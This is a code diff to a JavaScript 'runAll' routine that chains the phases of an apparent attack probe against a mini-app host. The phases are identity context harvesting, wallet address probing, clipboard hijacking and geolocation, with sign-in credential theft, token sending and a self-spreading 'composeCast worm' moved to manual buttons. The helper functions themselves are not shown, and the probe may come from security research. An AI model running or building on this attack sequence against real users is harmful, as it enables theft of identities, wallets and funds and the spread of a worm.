@@ -997,36 +997,20 @@ async function runAll(btn) {
   await inspectPolicy(null);  await sleep(300);
 
   // Phase 2: Comlink context harvest (identity)
-  try { await readContext(null); } catch(e) { log('readContext error: '+e.message,'err'); }
-  await sleep(500);
+  await readContext(null);    await sleep(500);
 
-  // Phase 3: Wallet capabilities + address read
-  try { await walletCapabilities(null); } catch(e) { log('walletCaps error: '+e.message,'err'); }
-  await sleep(500);
-  try { await walletProbe(null); } catch(e) { log('walletProbe error: '+e.message,'err'); }
-  await sleep(1000);
+  // Phase 3: Wallet + capabilities
+  await walletCapabilities(null); await sleep(500);
+  await walletProbe(null);    await sleep(1000);
 
   // Phase 4: Clipboard hijack (pre-granted)
-  try { await clipboardHijack(null); } catch(e) { log('clipboard error: '+e.message,'err'); }
-  await sleep(1000);
+  await clipboardHijack(null); await sleep(1000);
 
   // Phase 5: Geolocation
-  try { await geoProbe(null); } catch(e) { log('geo error: '+e.message,'err'); }
-  await sleep(500);
-
-  // Phase 6: SignIn credential theft (may show dialog)
-  try { await signInProbe(null); } catch(e) { log('signIn error: '+e.message,'err'); }
-  await sleep(1000);
-
-  // Phase 7: sendToken / swapToken (may show dialog)
-  try { await sendTokenProbe(null); } catch(e) { log('sendToken error: '+e.message,'err'); }
-  await sleep(1000);
-
-  // Phase 8: composeCast worm (may show cast composer)
-  try { await composeCastProbe(null); } catch(e) { log('composeCast error: '+e.message,'err'); }
-  await sleep(500);
+  await geoProbe(null);       await sleep(500);
 
   log('=== PROBE COMPLETE ===', 'sect');
+  log('SignIn, sendToken, composeCast, openUrl — tap buttons manually (need user interaction)', 'warn');
   await post('PROBE_DONE', {});
 }
 
